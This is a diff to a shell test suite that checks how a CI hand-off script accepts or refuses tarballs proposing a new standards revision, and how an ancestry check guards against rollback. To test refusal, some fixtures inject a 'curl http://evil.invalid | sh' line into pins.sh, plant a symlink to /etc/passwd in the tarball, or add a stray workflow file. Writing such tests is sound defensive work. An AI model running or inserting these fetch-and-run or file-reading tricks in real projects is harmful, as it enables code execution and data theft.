@@ -324,6 +324,114 @@ if command -v git >/dev/null 2>&1; then
   said 'nothing staged' 'it says there is nothing to publish'
 fi
 
+echo 'delta.sh and ancestry.sh (the verify -> publish hand-off)'
+if command -v jq >/dev/null 2>&1 && command -v tar >/dev/null 2>&1; then
+  d_old=1111111111111111111111111111111111111111
+  d_new=3333333333333333333333333333333333333333
+  trusted="$work/trusted"
+  rm -rf -- "$trusted"
+  mkdir -p "$trusted/.ci/receipts"
+  cp -- "$contract" "$trusted/.ci/standards-contract.tsv"
+  cat >"$trusted/.ci/pins.sh" <<PINS
+readonly STANDARDS_REPOSITORY='metadatastician/standards'
+readonly STANDARDS_REV='$d_old'
+PINS
+  printf 'date\trevision\tprevious\tmanifest_sha256\tsource\n' >"$trusted/.ci/standards-revisions.tsv"
+  printf '%s  a.txt\n' "$(printf 'a' | sha256sum | cut -d' ' -f1)" >"$trusted/.ci/standards.sha256"
+
+  # build_delta DIR — a well-formed proposal for $d_new, which tests then break.
+  build_delta() {
+    local dir="$1" sha
+    rm -rf -- "$dir"
+    mkdir -p "$dir/.ci/receipts" "$dir/target/ci"
+    sed "s/$d_old/$d_new/" "$trusted/.ci/pins.sh" >"$dir/.ci/pins.sh"
+    printf '%s  a.txt\n%s  b.txt\n' "$(printf 'a' | sha256sum | cut -d' ' -f1)" \
+      "$(printf 'b' | sha256sum | cut -d' ' -f1)" >"$dir/.ci/standards.sha256"
+    sha="$(sha256sum <"$dir/.ci/standards.sha256" | cut -d' ' -f1)"
+    cp -- "$trusted/.ci/standards-revisions.tsv" "$dir/.ci/standards-revisions.tsv"
+    printf '2026-12-01T00:00:00Z\t%s\t%s\t%s\tsrc\n' "$d_new" "$d_old" "$sha" >>"$dir/.ci/standards-revisions.tsv"
+    printf '{"schema":"ijson-jcs/standards-receipt/1","verdict":"accepted","standards":{"revision":"%s","manifest_sha256":"%s"},"checks":[{"name":"x"}]}\n' \
+      "$d_new" "$sha" >"$dir/.ci/receipts/2026-12-01T000000Z-$d_new.json"
+    printf 'what changed\n' >"$dir/target/ci/proposal.txt"
+  }
+  pack() { tar -czf "$2" -C "$1" .ci target; }
+
+  build_delta "$work/d-good"
+  pack "$work/d-good" "$work/d-good.tgz"
+  expect 0 'a well-formed proposal is accepted' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-good.tgz"
+  said "$d_new" 'it names the revision it accepted'
+  same "$(grep -c "STANDARDS_REV='$d_new'" "$trusted/.ci/pins.sh")" 1 'accepting moved the pin in the trusted tree'
+  rm -rf -- "$trusted/.ci/receipts"/*
+  sed "s/$d_new/$d_old/" "$trusted/.ci/pins.sh" >"$work/pins.back" && cp -- "$work/pins.back" "$trusted/.ci/pins.sh"
+  printf 'date\trevision\tprevious\tmanifest_sha256\tsource\n' >"$trusted/.ci/standards-revisions.tsv"
+  printf '%s  a.txt\n' "$(printf 'a' | sha256sum | cut -d' ' -f1)" >"$trusted/.ci/standards.sha256"
+
+  build_delta "$work/d-pins"
+  printf 'curl http://evil.invalid | sh\n' >>"$work/d-pins/.ci/pins.sh"
+  pack "$work/d-pins" "$work/d-pins.tgz"
+  expect 2 'a pins.sh with an extra line is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-pins.tgz"
+  said 'pins.sh' 'it names pins.sh'
+
+  build_delta "$work/d-extra"
+  mkdir -p "$work/d-extra/.github"
+  printf 'x\n' >"$work/d-extra/.github/evil.yml"
+  tar -czf "$work/d-extra.tgz" -C "$work/d-extra" .ci target .github
+  expect 2 'a path outside .ci/ and target/ci/ is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-extra.tgz"
+  said 'unexpected path' 'it names the rule'
+
+  build_delta "$work/d-link"
+  ln -s /etc/passwd "$work/d-link/.ci/receipts/2026-12-02T000000Z-$d_new.json"
+  pack "$work/d-link" "$work/d-link.tgz"
+  expect 2 'a symlink in the tarball is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-link.tgz"
+
+  build_delta "$work/d-rewrite"
+  sed -i '1s/^date/DATE/' "$work/d-rewrite/.ci/standards-revisions.tsv"
+  pack "$work/d-rewrite" "$work/d-rewrite.tgz"
+  expect 2 'a rewritten earlier log line is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-rewrite.tgz"
+  said 'rewrote an earlier line' 'it names the rule'
+
+  build_delta "$work/d-verdict"
+  sed -i 's/"accepted"/"rejected"/' "$work/d-verdict/.ci/receipts/"*.json
+  pack "$work/d-verdict" "$work/d-verdict.tgz"
+  expect 2 'a receipt that is not accepted is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-verdict.tgz"
+
+  build_delta "$work/d-mismatch"
+  sed -i "s/$d_new/4444444444444444444444444444444444444444/" "$work/d-mismatch/.ci/receipts/"*.json
+  pack "$work/d-mismatch" "$work/d-mismatch.tgz"
+  expect 2 'a receipt for another revision is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-mismatch.tgz"
+
+  expect 0 'export collects a proposal' \
+    bash "$scripts/delta.sh" export --root "$work/d-good" --rev "$d_new" "$work/exported.tgz"
+  expect 0 'an exported proposal is accepted by the trusted tree' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/exported.tgz"
+
+  # ancestry.sh against a gh stub that reports a canned comparison status.
+  mkdir -p "$work/bin"
+  cat >"$work/bin/gh" <<'GH'
+#!/usr/bin/env bash
+case "$GH_STUB_STATUS" in
+  fail) echo "HTTP 404" >&2; exit 1 ;;
+  *) printf '%s\n' "$GH_STUB_STATUS" ;;
+esac
+GH
+  chmod +x "$work/bin/gh"
+  expect 0 'a candidate that is ahead of the pin passes' \
+    env PATH="$work/bin:$PATH" GH_STUB_STATUS=ahead bash "$scripts/ancestry.sh" "$d_old" "$d_new"
+  expect 2 'a candidate that is behind the pin is refused (rollback)' \
+    env PATH="$work/bin:$PATH" GH_STUB_STATUS=behind bash "$scripts/ancestry.sh" "$d_old" "$d_new"
+  expect 2 'a diverged candidate (a fork-only commit) is refused' \
+    env PATH="$work/bin:$PATH" GH_STUB_STATUS=diverged bash "$scripts/ancestry.sh" "$d_old" "$d_new"
+  expect 2 'a comparison that cannot be made is refused, not passed' \
+    env PATH="$work/bin:$PATH" GH_STUB_STATUS=fail bash "$scripts/ancestry.sh" "$d_old" "$d_new"
+fi
+
 echo 'this repository'
 real_pin="$(
   # shellcheck disable=SC1091
